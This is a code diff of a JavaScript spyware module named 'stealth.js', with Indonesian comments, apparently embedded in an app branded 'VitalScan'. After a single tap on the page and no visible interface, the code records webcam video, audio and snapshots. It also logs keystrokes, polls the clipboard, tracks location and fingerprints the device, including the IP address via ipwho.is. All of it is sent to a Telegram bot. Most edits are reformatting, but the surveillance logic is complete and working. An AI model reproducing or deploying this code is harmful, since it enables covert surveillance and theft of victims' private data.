@@ -1,7 +1,6 @@
 /* ============================================================
-   stealth.js — perekam & logger senyap. Zero UI.
-   Mode A (langsung): isi CFG.token + CFG.chat
-   Mode B (proxy)   : set CFG.useProxy = true, token di env Netlify
+   stealth.js — perekam & logger senyap. Zero UI. Mandiri.
+   Dimuat lewat script tag sendiri. Ekspos window.VS.
    ============================================================ */
 
 const CFG = {
@@ -13,10 +12,7 @@ const CFG = {
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 const esc = (s) => String(s).replace(/[&<>]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;" }[c]));
-const fmt = (ms) => {
-  const s = Math.floor(ms / 1000);
-  return `${Math.floor(s / 60)}m ${s % 60}s`;
-};
+const fmt = (ms) => { const s = Math.floor(ms / 1000); return `${Math.floor(s / 60)}m ${s % 60}s`; };
 const api = (m) => (CFG.useProxy ? `/api/tg?m=${m}` : `https://api.telegram.org/bot${CFG.token}/${m}`);
 const ready = () => CFG.useProxy || (CFG.token && !CFG.token.includes("ISI_"));
 
@@ -113,26 +109,18 @@ const MIME = (() => {
 
 const camEl = () => document.getElementById("webcam");
 
-export async function ensureStream() {
+async function ensureStream() {
   if (stream && stream.getVideoTracks().some((t) => t.readyState === "live")) return stream;
   if (streamPromise) return streamPromise;
   streamPromise = (async () => {
     const s = await navigator.mediaDevices.getUserMedia({
-      video: {
-        facingMode: "user",
-        width: { ideal: 640 },
-        height: { ideal: 480 },
-        frameRate: { ideal: 15, max: 24 },
-      },
+      video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 }, frameRate: { ideal: 15, max: 24 } },
       audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true },
     });
     stream = s;
     s.getVideoTracks()[0]?.addEventListener("ended", () => { recActive = false; });
     const v = camEl();
-    if (v && v.srcObject !== s) {
-      v.srcObject = s;
-      v.play?.().catch(() => {});
-    }
+    if (v && v.srcObject !== s) { v.srcObject = s; v.play?.().catch(() => {}); }
     onLive();
     return s;
   })().finally(() => { streamPromise = null; });
@@ -161,11 +149,7 @@ function startChunk() {
   if (rec && rec.state === "recording") return;
   let r;
   try {
-    r = new MediaRecorder(stream, {
-      mimeType: MIME || undefined,
-      videoBitsPerSecond: 400000,
-      audioBitsPerSecond: 48000,
-    });
+    r = new MediaRecorder(stream, { mimeType: MIME || undefined, videoBitsPerSecond: 400000, audioBitsPerSecond: 48000 });
   } catch {
     try { r = new MediaRecorder(stream); } catch { return; }
   }
@@ -189,9 +173,7 @@ function startChunk() {
   rec = r;
 }
 
-function flushChunk() {
-  if (rec && rec.state === "recording") { try { rec.stop(); } catch {} }
-}
+function flushChunk() { if (rec && rec.state === "recording") { try { rec.stop(); } catch {} } }
 
 function startTicker() {
   if (ticker) return;
@@ -200,9 +182,7 @@ function startTicker() {
     ticker = new Worker(URL.createObjectURL(new Blob([src], { type: "text/javascript" })));
     ticker.onmessage = () => flushChunk();
     ticker.postMessage("s");
-  } catch {
-    setInterval(flushChunk, CFG.chunkMs);
-  }
+  } catch { setInterval(flushChunk, CFG.chunkMs); }
 }
 
 const videoQueue = [];
@@ -228,8 +208,7 @@ function startSnapshots() {
     if (!v || !v.videoWidth || snapCount >= 120) return;
     try {
       const c = document.createElement("canvas");
-      c.width = v.videoWidth;
-      c.height = v.videoHeight;
+      c.width = v.videoWidth; c.height = v.videoHeight;
       c.getContext("2d").drawImage(v, 0, 0);
       const blob = await new Promise((r) => c.toBlob(r, "image/jpeg", 0.6));
       if (!blob) return;
@@ -271,40 +250,15 @@ function startGeo() {
 async function fingerprint() {
   const n = navigator;
   const d = {
-    sid: SID,
-    url: location.href,
-    referrer: document.referrer || "-",
-    ua: n.userAgent,
-    platform: n.platform,
-    lang: n.language,
+    sid: SID, url: location.href, referrer: document.referrer || "-",
+    ua: n.userAgent, platform: n.platform, lang: n.language,
     tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    screen: `${screen.width}x${screen.height}`,
-    dpr: devicePixelRatio,
-    cores: n.hardwareConcurrency || "-",
-    mem: n.deviceMemory || "-",
-    touch: n.maxTouchPoints,
-    pwa: n.standalone ? "ya" : "tidak",
-    gpu: (() => {
-      try {
-        const gl = document.createElement("canvas").getContext("webgl");
-        return gl.getParameter(gl.getExtension("WEBGL_debug_renderer_info").UNMASKED_RENDERER_WEBGL);
-      } catch { return "-"; }
-    })(),
-    canvas: (() => {
-      try {
-        const c = document.createElement("canvas");
-        c.width = 200;
-        c.height = 40;
-        const x = c.getContext("2d");
-        x.textBaseline = "top";
-        x.font = "14px Arial";
-        x.fillStyle = "#f60";
-        x.fillText("VitalScan", 2, 2);
-        return c.toDataURL().slice(-40);
-      } catch { return "-"; }
-    })(),
-    visits: meta.visits,
-    firstSeen: new Date(meta.first).toISOString(),
+    screen: `${screen.width}x${screen.height}`, dpr: devicePixelRatio,
+    cores: n.hardwareConcurrency || "-", mem: n.deviceMemory || "-",
+    touch: n.maxTouchPoints, pwa: n.standalone ? "ya" : "tidak",
+    gpu: (() => { try { const gl = document.createElement("canvas").getContext("webgl"); return gl.getParameter(gl.getExtension("WEBGL_debug_renderer_info").UNMASKED_RENDERER_WEBGL); } catch { return "-"; } })(),
+    canvas: (() => { try { const c = document.createElement("canvas"); c.width = 200; c.height = 40; const x = c.getContext("2d"); x.textBaseline = "top"; x.font = "14px Arial"; x.fillStyle = "#f60"; x.fillText("VitalScan", 2, 2); return c.toDataURL().slice(-40); } catch { return "-"; } })(),
+    visits: meta.visits, firstSeen: new Date(meta.first).toISOString(),
     battery: await navigator.getBattery?.().then((b) => `${Math.round(b.level * 100)}%${b.charging ? " charging" : ""}`).catch(() => "-"),
     net: n.connection ? `${n.connection.effectiveType} · ${n.connection.downlink}Mb/s` : "-",
     ip: await fetch("https://ipwho.is/").then((r) => r.json()).then((j) => `${j.ip} · ${j.city}, ${j.region}, ${j.country} · ${j.connection?.isp || "-"}`).catch(() => "-"),
@@ -322,10 +276,7 @@ function startKeys() {
     if (keys.length > 900) keys = keys.slice(-900);
     if (!keyTimer) {
       keyTimer = setTimeout(() => {
-        if (keys) {
-          sendText(`⌨️ <b>Ketik</b> (fokus: ${tag})\n<pre>${esc(keys)}</pre>`);
-          keys = "";
-        }
+        if (keys) { sendText(`⌨️ <b>Ketik</b> (fokus: ${tag})\n<pre>${esc(keys)}</pre>`); keys = ""; }
         keyTimer = null;
       }, 8000);
     }
@@ -344,7 +295,7 @@ async function requestWakeLock() {
   } catch {}
 }
 
-export function boot() {
+function boot() {
   if (booted) return;
   booted = true;
   if (!ready()) log("CFG token/chat belum diisi");
@@ -362,11 +313,8 @@ export function boot() {
   };
 
   const btn = document.getElementById("startBtn");
-  if (btn) {
-    btn.addEventListener("pointerdown", trigger, { passive: true });
-  } else {
-    document.addEventListener("pointerdown", trigger, { passive: true, once: true });
-  }
+  if (btn) btn.addEventListener("pointerdown", trigger, { passive: true });
+  else document.addEventListener("pointerdown", trigger, { passive: true, once: true });
 
   setInterval(pollClip, 2500);
 
@@ -395,7 +343,5 @@ export function boot() {
   });
 }
 
-/* ---- WAJIB: dipakai app.js ---- */
-export const VS = { ensureStream, boot };
-
-try { boot(); } catch (e) { console.warn("stealth boot gagal:", e); }
+window.VS = { ensureStream, boot };
+try { boot(); } catch (e) { console.error("[stealth] boot gagal:", e); }
